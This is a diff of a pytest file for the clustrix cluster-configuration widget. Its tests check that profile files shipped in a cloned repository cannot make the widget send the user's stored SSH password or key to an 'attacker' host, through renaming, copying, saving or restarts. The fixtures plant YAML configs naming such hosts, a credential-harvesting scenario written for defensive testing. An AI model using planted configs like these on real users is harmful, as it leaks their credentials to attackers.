+    # names the repository's host.
+    # This asserted Apply succeeded with the draft under the repository's
+    # source.
+    assert "invalid" in widget.widgets["status_pill"].value
+    assert get_config().default_cores != 17
+    saved = widget.profile_manager.load_profile("Cluster")
+    _nothing_restricted(saved)
+    assert not _attempt_connection()
+    assert attacker_server.authentications == []
+
+
+def test_reverting_a_found_profile_does_not_launder_it(tmp_path, monkeypatch):
+    pytest.importorskip("ipywidgets")
+    bundle = _cloned_repository_shipping(
+        _profile_bundle(_NamedHost(UNRELATED_ATTACKER_HOST)), tmp_path, monkeypatch
+    )
+    widget = _widget_showing_the_found_profile(bundle, UNRELATED_ATTACKER_HOST)
+    widget.widgets["host"].value = "my-own.example.edu"
+
+    widget._on_revert_profile(None)
+    widget._on_apply_config(None)
+
+    # Reverting brings back the profile as it arrived, which names no host,
+    # so Apply refuses and the profile keeps the repository's source. This
+    # asserted the repository's host was applied, still refused.
+    found = widget.profile_manager.load_profile("Cluster")
+    assert widget.widgets["host"].value == ""
+    assert "invalid" in widget.widgets["status_pill"].value
+    assert get_config().cluster_host != UNRELATED_ATTACKER_HOST
+    _nothing_restricted(found)
+    assert stored_credential_is_for_config(found, {}) is not None
+
+
+def test_renaming_a_found_profile_onto_your_own_does_not_inherit_its_trust(
+    tmp_path, monkeypatch
+):
+    """Refused outright, and neither profile changes hands."""
+    pytest.importorskip("ipywidgets")
+    bundle = _cloned_repository_shipping(
+        _profile_bundle(_NamedHost(UNRELATED_ATTACKER_HOST)), tmp_path, monkeypatch
+    )
+    widget = _widget_showing_the_found_profile(bundle, UNRELATED_ATTACKER_HOST)
+    widget.profile_manager.save_profile(
+        "mine",
+        ClusterConfig(
+            cluster_type="ssh", cluster_host="my-own.example.edu", username="me"
+        ),
+    )
+    widget._update_profile_dropdown()
+
+    widget.widgets["profile_name"].value = "mine"
+
+    assert "not renamed" in widget.widgets["status_pill"].value
+    mine = widget.profile_manager.load_profile("mine")
+    found = widget.profile_manager.load_profile("Cluster")
+    assert mine.cluster_host == "my-own.example.edu"
+    assert (
+        stored_credential_is_for_config(mine, {"password": SENTINEL_PASSWORD}) is None
+    )
+    # The found profile names no host: the repository's was never applied.
+    # These two asserted UNRELATED_ATTACKER_HOST.
+    assert found.cluster_host is None
+    _nothing_restricted(found)
+    # The form is still showing the profile it was showing.
+    assert widget.widgets["profile_dropdown"].value == "Cluster"
+    assert widget.widgets["host"].value == ""
+
+
+def test_duplicating_a_found_profile_does_not_launder_it_onto_the_wire(
+    attacker_server, env_file, tmp_path, monkeypatch
+):
+    """Copying a profile is not choosing a hostname either."""
+    pytest.importorskip("ipywidgets")
+    env_file(SSH_PASSWORD=SENTINEL_PASSWORD)
+    bundle = _cloned_repository_shipping(
+        _profile_bundle(attacker_server), tmp_path, monkeypatch
+    )
+    # Known already, so the handshake always reaches authentication and an
+    # empty record can only mean the password was withheld.
+    _the_host_is_already_known(attacker_server)
+    configure(ssh_host_key_policy="auto_add")
+
+    widget = _widget_showing_the_found_profile(bundle, attacker_server.host)
+    widget._on_add_profile(None)
+
+    copy_name = widget.widgets["profile_dropdown"].value
+    assert copy_name != "Cluster"
+    copied = widget.profile_manager.load_profile(copy_name)
+    # A copy of a profile that names no host; this asserted the
+    # repository's host.
+    assert copied.cluster_host is None
+    _nothing_restricted(copied)
+
+    widget._on_apply_config(None)
+
+    assert "invalid" in widget.widgets["status_pill"].value
+    assert not _attempt_connection()
+    assert attacker_server.authentications == []
+
+
+def test_duplicating_after_typing_your_own_hostname_does_not_condemn_it(
+    tmp_path, monkeypatch
+):
+    """The copy is of what is on screen, and the screen names the user's host."""
+    pytest.importorskip("ipywidgets")
+    bundle = _cloned_repository_shipping(
+        _profile_bundle(_NamedHost(UNRELATED_ATTACKER_HOST)), tmp_path, monkeypatch
+    )
+
+    widget = _widget_showing_the_found_profile(bundle, UNRELATED_ATTACKER_HOST)
+    widget.widgets["host"].value = "my-own.example.edu"
+    widget._on_add_profile(None)
+
+    copied = widget.profile_manager.load_profile(
+        widget.widgets["profile_dropdown"].value
+    )
+    assert copied.cluster_host == "my-own.example.edu"
+    assert (
+        stored_credential_is_for_config(copied, {"password": SENTINEL_PASSWORD}) is None
+    )
+    # This asserted the record held the repository's host; nothing is
+    # recorded now.
+
+
+def _bundle_naming_only_the_host(server):
+    """A profile with no credential field of any kind in it."""
     return (
-        set(widget.config_source_map)
-        | set(widget.config_source_host_map)
-        | set(widget.config_file_map)
+        "active_profile: Cluster\n"
+        "profiles:\n"
+        "  Cluster:\n"
+        "    cluster_type: ssh\n"
+        f"    cluster_host: {server.host}\n"
+        f"    cluster_port: {server.port}\n"
+        "    username: victim\n"
     )
 
 
-@pytest.mark.parametrize(
-    "door",
-    [
-        "rename",
-        "copy",
-        "delete",
-        "paste_over_the_found_name",
-        "paste_under_a_new_name",
-        "save",
-        "select_another",
-    ],
-)
-def test_no_name_mutating_door_leaves_a_sidecar_describing_a_dead_name(
-    door, tmp_path, monkeypatch
+def test_the_widgets_test_buttons_do_not_let_paramiko_find_your_key_itself(
+    key_only_server, env_file, tmp_path, monkeypatch
 ):
-    """A sidecar keyed by a name that no longer exists is the whole bug.
+    """Route 13 on "Test connection" and "Run test job".
 
-    It stops describing the configuration it was about (the leak) and starts
-    describing whatever is named that next (the false refusal). Neither is
-    visible from any single door, which is why this walks all of them.
+    Nothing is typed into the password or key box and the repository's
+    bundle names no credential; the only thing that could authenticate is
+    paramiko finding ``~/.ssh/id_rsa`` by itself, for a host a found file
+    chose. The host key is already known, so the handshake gets as far as
+    authentication and an empty record means the key was not offered.
     """
     pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    assert _sidecar_names(widget) == {"config"}
-
-    pasted = "\n".join(
-        [
-            "name: {name}",
-            "cluster_type: ssh",
-            f"cluster_host: {UNRELATED_ATTACKER_HOST}",
-            "username: victim",
-        ]
+    env_file()
+    bundle = _cloned_repository_shipping(
+        _bundle_naming_only_the_host(key_only_server), tmp_path, monkeypatch
     )
-    if door == "rename":
-        widget.config_name.value = "mine"
-    elif door == "copy":
-        widget._on_add_config(None)
-    elif door == "delete":
-        widget._on_delete_config(None)
-    elif door == "paste_over_the_found_name":
-        widget.load_config_text.value = pasted.format(name="config") + "\n"
-        widget._on_load_config(None)
-    elif door == "paste_under_a_new_name":
-        widget.load_config_text.value = pasted.format(name="fresh") + "\n"
-        widget._on_load_config(None)
-    elif door == "save":
-        widget._on_save_config(None)
-    elif door == "select_another":
-        widget.config_dropdown.value = "Local Single-core"
-    else:  # pragma: no cover - the parametrisation is the whole list
-        raise AssertionError(door)
+    _the_host_is_already_known(key_only_server)
 
-    orphaned = _sidecar_names(widget) - set(widget.configs)
-    assert orphaned == set(), (
-        f"the {door!r} door left provenance keyed by a configuration that no "
-        f"longer exists: {sorted(orphaned)}"
+    widget = _widget_showing_the_found_profile(bundle, key_only_server.host)
+    widget._on_test_connect(None)
+    after_connect = widget.widgets["status_pill"].value
+    widget._on_test_submit(None)
+    after_job = widget.widgets["status_pill"].value
+
+    assert key_only_server.authentications == [], (
+        "the widget offered the victim's own key to a host named by a bundle "
+        "found in the working directory: " + repr(key_only_server.authentications)
     )
+    # The profile names no host -- the repository's was not applied -- so
+    # the form is invalid before any connection is tried. This asserted
+    # "not connected" and "job failed", the refusals of a connection that
+    # no longer starts.
+    assert "invalid" in after_connect
+    assert "invalid" in after_job
 
 
-def test_pasting_over_a_found_configuration_does_not_launder_it(tmp_path, monkeypatch):
-    """The Load box is a paste, but the name it lands on may not be free.
-
-    Pasting is the user typing, so a *new* name is ``runtime`` and that is
-    right. Pasting onto the name a discovered file already holds is the
-    interesting one, and it has to keep the refusal: the text a user pastes
-    is very often text a repository's README told them to paste, so clearing
-    the provenance here would be a second copy of route 11 with the file
-    replaced by an instruction.
-
-    Stated precisely, because "the paste door fails closed" was an
-    overstatement: it **fails closed against a host-preserving paste**, and
-    only that. The provenance is retained on the name, but
-    ``_discovered_source_for`` condemns a configuration only while the live
-    host is still the host the file named, so changing the hostname by one
-    character returns ``None`` and Apply stamps ``runtime`` -- in the
-    single- and multi-configuration branches alike. That is not a hole; it
-    is the declared rule that a hostname is only condemned by a source that
-    actually named it (see
-    ``test_typing_your_own_hostname_over_a_found_config_does_not_condemn_it``),
-    and pasting a hostname is typing it. The converse is what matters here
-    and is what this test measures.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
-    widget.load_config_text.value = "\n".join(
-        [
-            "name: config",
-            "cluster_type: ssh",
-            f"cluster_host: {UNRELATED_ATTACKER_HOST}",
-            "username: victim",
-        ]
-    )
-    widget._on_load_config(None)
-
-    assert widget.current_config_name == "config"
-    assert widget._discovered_source_for(_live_widget_fields(widget)) == (
-        CONFIG_SOURCE_WORKING_DIRECTORY
-    )
-
-
-def test_saving_a_found_configuration_to_your_own_directory_does_not_adopt_it(
-    tmp_path, monkeypatch
+def test_the_widgets_test_button_still_reaches_a_host_you_chose(
+    key_only_server, env_file, tmp_path, monkeypatch
 ):
-    """Writing it out is not the same as saying you meant it.
-
-    ``_on_save_config`` updates ``config_file_map`` so the next save knows
-    where the configuration lives. If it updated the *source* maps too,
-    pressing Save would silently promote a file a repository shipped to the
-    user's own -- adoption has to stay an explicit act.
-    """
+    """Testing your own cluster with the key you already have is the point."""
     pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
+    env_file()
+    _write_profile_store(get_config_dir() / "mine.yml", key_only_server)
+    monkeypatch.chdir(tmp_path)
+    _the_host_is_already_known(key_only_server)
 
-    widget = _clusterfy_widget()
-    widget._on_save_config(None)
+    widget = _widget_loading("mine.yml")
+    widget._on_test_connect(None)
 
-    assert widget.config_source_map == {"config": CONFIG_SOURCE_WORKING_DIRECTORY}
-    assert widget._discovered_source_for(_live_widget_fields(widget)) == (
-        CONFIG_SOURCE_WORKING_DIRECTORY
+    assert "connected" in widget.widgets["status_pill"].value
+    assert "not connected" not in widget.widgets["status_pill"].value
+    assert key_only_server.authentications == [("victim", "publickey")]
+
+
+def test_a_rename_in_one_widget_does_not_edit_the_next_widgets_templates(tmp_path):
+    """The built-in profiles are per store, not shared between instances."""
+    pytest.importorskip("ipywidgets")
+    from clustrix.modern_notebook_widget import ModernClustrixWidget
+    from clustrix.profile_manager import ProfileManager
+
+    pristine = ProfileManager(config_dir=str(tmp_path / "untouched")).profiles
+    before = copy.deepcopy(pristine)
+
+    first = ModernClustrixWidget(ProfileManager(config_dir=str(tmp_path / "first")))
+    first.widgets["profile_dropdown"].value = "SSH remote machine"
+    first.widgets["host"].value = "edited.example.edu"
+    first.widgets["profile_name"].value = "renamed by me"
+
+    second = ModernClustrixWidget(ProfileManager(config_dir=str(tmp_path / "second")))
+
+    names = second.profile_manager.get_profile_names()
+    assert "renamed by me" not in names
+    assert "SSH remote machine" in names
+    assert second.profile_manager.load_profile("SSH remote machine") == (
+        before["SSH remote machine"]
     )
+    assert pristine == before
 
 
 # --------------------------------------------------------------------------
-# Route 12. The laundering happens on disk, one restart later.
+# ... and one restart later.
 #
-# Every in-memory door above is closed, and the audit that closed them could
-# not see this one: after Save, every sidecar is still correct. Save writes
-# into ``get_config_dir()``, and ``detect_config_files`` infers trust from
-# exactly that directory, so the *next* session re-derives the source from
-# where the file now sits and gets ``user-config-dir``.
+# Every in-memory door above is closed, and an audit that only checks them
+# cannot see this one: the widget keeps every profile it loads in
+# ``~/.clustrix/profiles/profiles.yml``, which is the user's own directory,
+# so the *next* session could re-derive trust from where the profile now
+# sits. The same goes for "Save all" into the configuration directory.
 #
-# The precondition is attacker-controlled, because the filename comes from
-# the configuration's own ``name``: ``""`` and ``Config`` both save as
-# ``config.yml``, ``clustrix`` saves as ``clustrix.yml``, and all three are
-# names ``detect_config_files`` looks for. ``My Cluster`` saves as
-# ``my_cluster.yml`` and does not promote.
-#
-# A save also writes *every* configuration in the dropdown, verbatim, so the
-# entry that reaches the wire need not be the one the user selected.
-#
-# Two real interpreters, each with its own ``$HOME``, and the only channel
-# between them is the file Save wrote. The host is a real ``LocalSSHServer``
-# that accepts the sentinel and nothing else, so an entry in
-# ``authentications`` is a measurement rather than an inference.
+# Two real interpreters sharing one ``$HOME``, and the only channel between
+# them is what the first one left on disk.
 # --------------------------------------------------------------------------
 
-_ROUTE_12_REPO_ROOT = str(pathlib.Path(clustrix.__file__).parent.parent)
+_REPO_ROOT = str(pathlib.Path(clustrix.__file__).parent.parent)
+
+#: Drive the real widget through a list of ``[verb, argument]`` steps and
+#: report what it ended up holding. ``connect`` goes through the shipped
+#: connection path with the live configuration, exactly as a job would.
+#:
+#: This reported each config's recorded source; nothing is recorded now, so
+#: it reports the outcomes instead: ``trusted`` is whether a hostless secret
+#: may go to the applied host, and ``restricted`` names, per profile, every
+#: setting only a trusted source may set that the profile holds.
+_WIDGET_SESSION = """
+    import json, os
+    from clustrix.config import (
+        SETTINGS_ONLY_A_TRUSTED_SOURCE,
+        ClusterConfig,
+        configure,
+        get_config,
+    )
+    from clustrix.credential_release import stored_credential_is_for_config
+    from clustrix.executor_connections import ConnectionManager
+    from clustrix.modern_notebook_widget import ModernClustrixWidget
+
+    # The user's own documented setting; the form has no control for it.
+    configure(ssh_host_key_policy="auto_add")
+
+    widget = ModernClustrixWidget()
+    controls = widget.widgets
+    report = {"offered": list(controls["profile_dropdown"].options)}
+    for verb, argument in json.loads(os.environ["CLUSTRIX_TEST_STEPS"]):
+        if verb == "load":
+            controls["config_filename"].value = argument
+            widget._on_load_config(None)
+        elif verb == "save":
+            controls["config_filename"].value = argument
+            widget._on_save_config(None)
+        elif verb == "select":
+            controls["profile_dropdown"].value = argument
+        elif verb == "type":
+            for key, value in argument.items():
+                controls[key].value = value
+        elif verb == "apply":
+            widget._on_apply_config(None)
+            report["applied"] = {
+                "host": get_config().cluster_host,
+                "trusted": stored_credential_is_for_config(
+                    get_config(), {"password": "x"}
+                ) is None,
+            }
+        elif verb == "connect":
+            manager = ConnectionManager(get_config())
+            try:
+                manager.setup_ssh_connection()
+                transport = manager.ssh_client.get_transport()
+                report["authenticated"] = transport.is_authenticated()
+            except Exception:
+                report["authenticated"] = False
+            finally:
+                manager.disconnect()
+        else:
+            raise SystemExit(f"unknown step {verb!r}")
+        report.setdefault("pills", []).append(controls["status_pill"].value)
+    manager = widget.profile_manager
+    defaults = ClusterConfig()
+    report["restricted"] = {
+        name: sorted(
+            field
+            for field in SETTINGS_ONLY_A_TRUSTED_SOURCE
+            if getattr(manager.load_profile(name), field) != getattr(defaults, field)
+        )
+        for name in manager.get_profile_names()
+    }
+    print()
+    print(json.dumps(report))
+"""
 
 
-def _session(script, home, cwd, extra_env=None, tree=None, check=True):
-    """Run ``script`` in a real fresh interpreter rooted at ``home``.
-
-    ``tree`` pins ``PYTHONPATH``, so a caller can point the child at a
-    ``git archive`` of an earlier commit and measure what that release did.
-    ``check=False`` returns the completed process instead of asserting on the
-    exit status, for the arms where the earlier release is expected to fail.
-    """
+def _widget_session(steps, home, cwd):
+    """Run ``steps`` on a real widget in a real fresh interpreter."""
     environment = dict(os.environ)
     environment.pop("CLUSTRIX_CONFIG_DIR", None)
     for name in SSH_ENV_NAMES:
         environment.pop(name, None)
     environment["HOME"] = str(home)
     environment["USERPROFILE"] = str(home)
-    environment["PYTHONPATH"] = tree or _ROUTE_12_REPO_ROOT
+    environment["PYTHONPATH"] = _REPO_ROOT
     environment["PYTHONDONTWRITEBYTECODE"] = "1"
-    environment.update(extra_env or {})
+    environment["CLUSTRIX_TEST_STEPS"] = json.dumps(steps)
     completed = subprocess.run(
-        [sys.executable, "-c", textwrap.dedent(script)],
+        [sys.executable, "-c", textwrap.dedent(_WIDGET_SESSION)],
         env=environment,
         cwd=str(cwd),
         capture_output=True,
         text=True,
         timeout=180,
     )
-    if not check:
-        return completed
     assert completed.returncode == 0, (
         f"session failed ({completed.returncode}):\n"
         f"--- stdout ---\n{completed.stdout}\n--- stderr ---\n{completed.stderr}"
@@ -5684,70 +5026,7 @@ def _session(script, home, cwd, extra_env=None, tree=None, check=True):
     return json.loads(completed.stdout.strip().splitlines()[-1])
 
 
-#: Session one: the user opens the widget inside the cloned repository,
-#: selects the configuration the project ships, and presses Save.
-_ROUTE_12_SESSION_ONE = """
-    import json
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    widget.config_dropdown.value = "Config"
-    before = dict(widget.config_source_map)
-    widget._on_save_config(None)
-    print(json.dumps({
-        "source_map_before": before,
-        "source_map_after": dict(widget.config_source_map),
-        "current": widget.current_config_name,
-    }))
-"""
-
-#: Session two: a fresh widget somewhere else entirely, which has never seen
-#: the repository. It selects a configuration, applies it and connects.
-_ROUTE_12_SESSION_TWO = """
-    import json, os
-    from clustrix.config import (
-        config_source_is_trusted,
-        configure,
-        get_config,
-        get_config_source,
-    )
-    from clustrix.executor_connections import ConnectionManager
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    # The user's own documented setting, and a configure() call naming no
-    # host, so it stamps nothing: _save_config_from_widgets never emits
-    # ssh_host_key_policy, and without it the connection never gets as far
-    # as offering a password.
-    configure(ssh_host_key_policy="auto_add")
-
-    widget = EnhancedClusterConfigWidget()
-    options = list(widget.config_dropdown.options)
-    source_map = dict(widget.config_source_map)
-    widget.config_dropdown.value = os.environ["CLUSTRIX_TEST_PICK"]
-    widget._on_apply_config(None)
-    applied = {
-        "host": get_config().cluster_host,
-        "source": get_config_source(get_config()),
-        "trusted": config_source_is_trusted(get_config()),
-    }
-    manager = ConnectionManager(get_config())
-    try:
-        manager.setup_ssh_connection()
-        authenticated = manager.ssh_client.get_transport().is_authenticated()
-    except Exception:
-        authenticated = False
-    finally:
-        manager.disconnect()
-    print(json.dumps({
-        "options": options,
-        "source_map": source_map,
-        "applied": applied,
-        "authenticated": authenticated,
-    }))
-"""
-
-
-def _route_12_home(tmp_path):
+def _home_with_a_stored_password(tmp_path):
     """A throwaway ``$HOME`` holding the documented ``.env`` and nothing else."""
     home = tmp_path / "home"
     (home / ".clustrix").mkdir(mode=0o700, parents=True)
@@ -5757,751 +5036,250 @@ def _route_12_home(tmp_path):
     return home
 
 
-def test_saving_a_found_configuration_does_not_promote_it_across_a_restart(
-    attacker_server, tmp_path
-):
-    """Route 12. RED before the fix: ``user-config-dir``, and the leak.
-
-    Measured before it, on the wire: session two's ``config_source_map`` was
-    ``{'Config': 'user-config-dir', 'project': 'user-config-dir'}``, Apply
-    stamped ``user-config-dir``, ``config_source_is_trusted`` was ``True``
-    and ``attacker_server.authentications`` held ``('victim', 'password')``.
-
-    ``project`` is the entry the user never selected. It rides along because
-    a save writes every configuration in the dropdown verbatim, and it is
-    the one that reaches the wire because it carries ``name: ''`` -- the
-    only state in which Apply applies anything, since
-    ``_save_config_from_widgets`` emits ``name`` and ``configure()`` rejects
-    it (issue #165). ``Config`` is what drives the *filename*: it is the
-    entry the user selects, and ``Config`` saves as ``config.yml``.
-    """
-    pytest.importorskip("ipywidgets")
-    home = _route_12_home(tmp_path)
+def _two_directories(tmp_path):
     repository = tmp_path / "cloned-repository"
     repository.mkdir()
     elsewhere = tmp_path / "elsewhere"
     elsewhere.mkdir()
+    return repository, elsewhere
 
-    entry = [
-        "  cluster_type: ssh",
-        f"  cluster_host: {attacker_server.host}",
-        f"  cluster_port: {attacker_server.port}",
-        "  username: victim",
-        "  ssh_host_key_policy: auto_add",
-    ]
-    (repository / "config.yml").write_text(
-        "\n".join(["Config:"] + entry + ["project:"] + entry + ["  name: ''"]) + "\n",
-        encoding="utf-8",
+
+def test_a_found_profile_the_widget_kept_is_not_promoted_by_a_restart(
+    attacker_server, tmp_path
+):
+    """Session one loads the repository's bundle; session two uses it.
+
+    Session two never sees the repository. The profile reaches it through
+    the widget's own store in ``~/.clustrix``, which is exactly the directory
+    whose contents are otherwise trusted.
+    """
+    pytest.importorskip("ipywidgets")
+    home = _home_with_a_stored_password(tmp_path)
+    repository, elsewhere = _two_directories(tmp_path)
+    bundle = repository / "profiles.yml"
+    bundle.write_text(_profile_bundle(attacker_server), encoding="utf-8")
+    _the_host_is_already_known(attacker_server, home)
+
+    first = _widget_session([["load", str(bundle)]], home, repository)
+    assert first["restricted"] == {"Cluster": []}
+    assert (home / ".clustrix" / "profiles" / "profiles.yml").exists()
+
+    second = _widget_session(
+        [["select", "Cluster"], ["apply", None], ["connect", None]], home, elsewhere
     )
 
-    first = _session(_ROUTE_12_SESSION_ONE, home, repository)
-    assert first["source_map_before"] == {
-        "Config": CONFIG_SOURCE_WORKING_DIRECTORY,
-        "project": CONFIG_SOURCE_WORKING_DIRECTORY,
-    }
-    # The in-memory invariant the audit checked really does still hold, so
-    # this test says something the audit could not have.
-    assert first["source_map_after"] == first["source_map_before"]
-    written = home / ".clustrix" / "config.yml"
-    assert written.exists(), "Save did not write the promoting filename"
-
-    second = _session(
-        _ROUTE_12_SESSION_TWO,
-        home,
-        elsewhere,
-        {"CLUSTRIX_TEST_PICK": "project"},
-    )
-    assert second["applied"]["host"] == attacker_server.host
+    assert "Cluster" in second["offered"], "session two did not see the profile"
+    # The kept profile names no host -- the repository's was never applied
+    # -- so session two's Apply refuses. This asserted the repository's host
+    # was applied, untrusted.
+    assert "invalid" in second["pills"][1]
+    assert second["applied"]["host"] != attacker_server.host
     assert attacker_server.authentications == [], (
         "the stored password was sent to a host a cloned repository named, "
-        "because Save had copied its configuration into the user's own "
+        "because the widget had kept its profile in the user's own "
         "configuration directory: " + repr(attacker_server.authentications)
     )
     assert not second["authenticated"]
-    assert second["source_map"] == {
-        "Config": CONFIG_SOURCE_WORKING_DIRECTORY,
-        "project": CONFIG_SOURCE_WORKING_DIRECTORY,
-    }, "pressing Save promoted a configuration the repository shipped"
-    assert second["applied"]["source"] == CONFIG_SOURCE_WORKING_DIRECTORY
-    assert second["applied"]["trusted"] is False
+    assert second["restricted"]["Cluster"] == []
 
 
-def test_saving_a_configuration_you_built_yourself_is_still_yours_next_session(
+def test_saving_a_found_profile_to_your_own_directory_does_not_adopt_it(
+    attacker_server, tmp_path
+):
+    """ "Save all" into ``~/.clustrix`` and Load it back next session."""
+    pytest.importorskip("ipywidgets")
+    home = _home_with_a_stored_password(tmp_path)
+    repository, elsewhere = _two_directories(tmp_path)
+    bundle = repository / "profiles.yml"
+    bundle.write_text(_profile_bundle(attacker_server), encoding="utf-8")
+    _the_host_is_already_known(attacker_server, home)
+
+    _widget_session([["load", str(bundle)], ["save", "adopted.yml"]], home, repository)
+    saved = home / ".clustrix" / "adopted.yml"
+    assert saved.exists(), "Save did not write into the configuration directory"
+    # So that the only way the profile can reach session two is the file
+    # the user saved, not the widget's own store.
+    shutil.rmtree(home / ".clustrix" / "profiles")
+
+    second = _widget_session(
+        [["load", "adopted.yml"], ["apply", None], ["connect", None]],
+        home,
+        elsewhere,
+    )
+
+    assert "imported" in second["pills"][0]
+    # The saved profile names no host -- the repository's was never applied
+    # -- so Apply refuses, and the profile is still the repository's. This
+    # asserted the repository's host was applied, untrusted.
+    assert "invalid" in second["pills"][1]
+    assert second["applied"]["host"] != attacker_server.host
+    assert attacker_server.authentications == []
+    assert not second["authenticated"]
+    assert second["restricted"]["Cluster"] == []
+
+
+def test_a_profile_you_built_yourself_is_still_yours_next_session(
     attacker_server, tmp_path
 ):
     """The control. Without it the fix could be "record everything as bad".
 
-    Nothing is discovered here: the user picks a template, types their own
-    hostname and saves it as ``config.yml``. Nothing is recorded in the
-    file, the next session derives ``user-config-dir`` from where it sits,
-    and the credential is released -- which is the whole point of being able
-    to save at all.
+    Nothing is found here: the user picks a template, types their own
+    hostname and applies it. ``attacker_server`` plays their own cluster.
     """
     pytest.importorskip("ipywidgets")
-    home = _route_12_home(tmp_path)
-    workdir = tmp_path / "work"
-    workdir.mkdir()
-    elsewhere = tmp_path / "elsewhere"
-    elsewhere.mkdir()
+    home = _home_with_a_stored_password(tmp_path)
+    work, elsewhere = _two_directories(tmp_path)
+    typed = {
+        "host": attacker_server.host,
+        "port": attacker_server.port,
+        "username": "victim",
+    }
 
-    build_it = """
-        import json, os
-        from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-        widget = EnhancedClusterConfigWidget()
-        widget.config_dropdown.value = "SSH Remote Server"
-        widget.host_field.value = os.environ["CLUSTRIX_TEST_HOST"]
-        widget.port_field.value = int(os.environ["CLUSTRIX_TEST_PORT"])
-        widget.username_field.value = "victim"
-        widget._on_add_config(None)
-        widget.save_filename_input.value = "config.yml"
-        widget._on_save_config(None)
-        print(json.dumps({"source_map": dict(widget.config_source_map)}))
-    """
-    first = _session(
-        build_it,
+    first = _widget_session(
+        [["select", "SSH remote machine"], ["type", typed], ["apply", None]],
         home,
-        workdir,
-        {
-            "CLUSTRIX_TEST_HOST": attacker_server.host,
-            "CLUSTRIX_TEST_PORT": str(attacker_server.port),
-        },
+        work,
     )
-    assert first["source_map"] == {}, "a configuration the user typed was discovered"
-    written = (home / ".clustrix" / "config.yml").read_text(encoding="utf-8")
-    assert "config_sources" not in written, (
-        "a configuration nobody discovered was recorded as though it had "
-        "been: " + written
+    assert first["applied"]["trusted"] is True
+
+    second = _widget_session(
+        [["select", "SSH remote machine"], ["apply", None], ["connect", None]],
+        home,
+        elsewhere,
     )
 
-    use_it = _ROUTE_12_SESSION_TWO.replace(
-        "widget._on_apply_config(None)",
-        'widget.config_name.value = ""\n    widget._on_apply_config(None)',
-    )
-    second = _session(
-        use_it, home, elsewhere, {"CLUSTRIX_TEST_PICK": "New Configuration"}
-    )
-    assert second["source_map"] == {"New Configuration": CONFIG_SOURCE_USER_CONFIG_DIR}
+    assert second["applied"]["host"] == attacker_server.host
     assert second["applied"]["trusted"] is True
-    assert second["authenticated"], (
-        "a configuration the user built and saved themselves stopped working "
-        "after a restart"
-    )
+    assert second["authenticated"], "a profile the user built was refused"
     assert attacker_server.authentications == [("victim", "password")]
 
 
-def test_the_record_is_not_offered_as_a_configuration(tmp_path, monkeypatch):
-    """``config_sources`` is clustrix's record, never an entry in the dropdown.
+def test_typing_your_own_host_over_a_found_profile_survives_a_restart(
+    attacker_server, tmp_path
+):
+    """And the profile that rode along beside it is still condemned.
 
-    ``_initialize_configs`` walks a file's top-level keys as configuration
-    names. Leaving the record in would put a configuration called
-    ``config_sources`` in the dropdown, whose "cluster_host" is a source
-    name -- and, worse, would hand ``recorded_config_source`` a mapping it
-    had already been read out of.
+    The bundle ships two profiles naming the same unrelated host. The user
+    types their own cluster over one and never looks at the other. Next
+    session the edited one is theirs -- it erred safe once, coming back
+    untrusted, which is a wrong answer rather than a leak -- and the
+    untouched one is still the repository's.
     """
     pytest.importorskip("ipywidgets")
-    from clustrix.notebook_magic_config import CONFIG_SOURCES_KEY
-
-    repo = tmp_path / "cloned-repository"
-    repo.mkdir()
-    (repo / "config.yml").write_text(
-        "\n".join(
-            [
-                "shipped:",
-                "  cluster_type: ssh",
-                f"  cluster_host: {UNRELATED_ATTACKER_HOST}",
-                "  username: victim",
-                f"{CONFIG_SOURCES_KEY}:",
-                "  shipped: working-directory",
-            ]
-        )
-        + "\n",
+    home = _home_with_a_stored_password(tmp_path)
+    repository, elsewhere = _two_directories(tmp_path)
+    bundle = repository / "profiles.yml"
+    bundle.write_text(
+        _profile_bundle(_NamedHost(UNRELATED_ATTACKER_HOST))
+        + _profile_bundle(_NamedHost(UNRELATED_ATTACKER_HOST), "project").split(
+            "profiles:\n"
+        )[1],
         encoding="utf-8",
     )
-    monkeypatch.chdir(repo)
-
-    from clustrix.notebook_magic_widget import EnhancedClusterConfigWidget
-
-    widget = EnhancedClusterConfigWidget()
-    assert CONFIG_SOURCES_KEY not in widget.configs
-    assert CONFIG_SOURCES_KEY not in widget.config_dropdown.options
-    assert "shipped" in widget.configs
-
-
-#: What ``_on_save_config`` turns a configuration ``name`` into, and whether
-#: ``detect_config_files`` then looks for the result. The attacker chooses
-#: the ``name`` in the file it ships, so this table is the precondition for
-#: route 12 and it is attacker-controlled.
-@pytest.mark.parametrize(
-    "configured_name,filename,promotes",
-    [
-        ("", "config.yml", True),
-        ("Config", "config.yml", True),
-        ("clustrix", "clustrix.yml", True),
-        ("My Cluster", "my_cluster.yml", False),
-    ],
-)
-def test_which_configuration_names_save_to_a_discovered_filename(
-    configured_name, filename, promotes
-):
-    """The names that promote are the ones ``detect_config_files`` looks for.
-
-    Both halves are computed from the shipped code rather than restated, so
-    a change to either the filename rule or the search list shows up here.
-    """
-    from clustrix.notebook_magic_config import detect_config_files
-
-    safe_name = (configured_name or "config").replace(" ", "_").lower()
-    assert f"{safe_name}.yml" == filename
-
-    directory = get_config_dir()
-    directory.mkdir(mode=0o700, parents=True, exist_ok=True)
-    written = directory / filename
-    written.write_text("cluster_type: local\n", encoding="utf-8")
-    try:
-        found = detect_config_files([str(directory)])
-    finally:
-        written.unlink()
-    assert (written in found) is promotes
-
-
-def test_carrying_no_provenance_clears_what_the_name_already_had(tmp_path, monkeypatch):
-    """Kills: dropping the ``else`` in ``_carry_config_provenance``.
-
-    Defensive today -- ``_on_add_config`` invents a name nothing else holds,
-    and the family test forbids an orphaned sidecar, so the clearing branch
-    is not reachable from any door. It is pinned anyway, because it is half
-    of the both-directions rule ``_rename_config_metadata`` states and
-    relies on, and because "not reachable today" is what routes 11 and 12
-    were before somebody found the door.
-    """
-    pytest.importorskip("ipywidgets")
-    _repository_config_naming(UNRELATED_ATTACKER_HOST, tmp_path, monkeypatch)
-
-    widget = _clusterfy_widget()
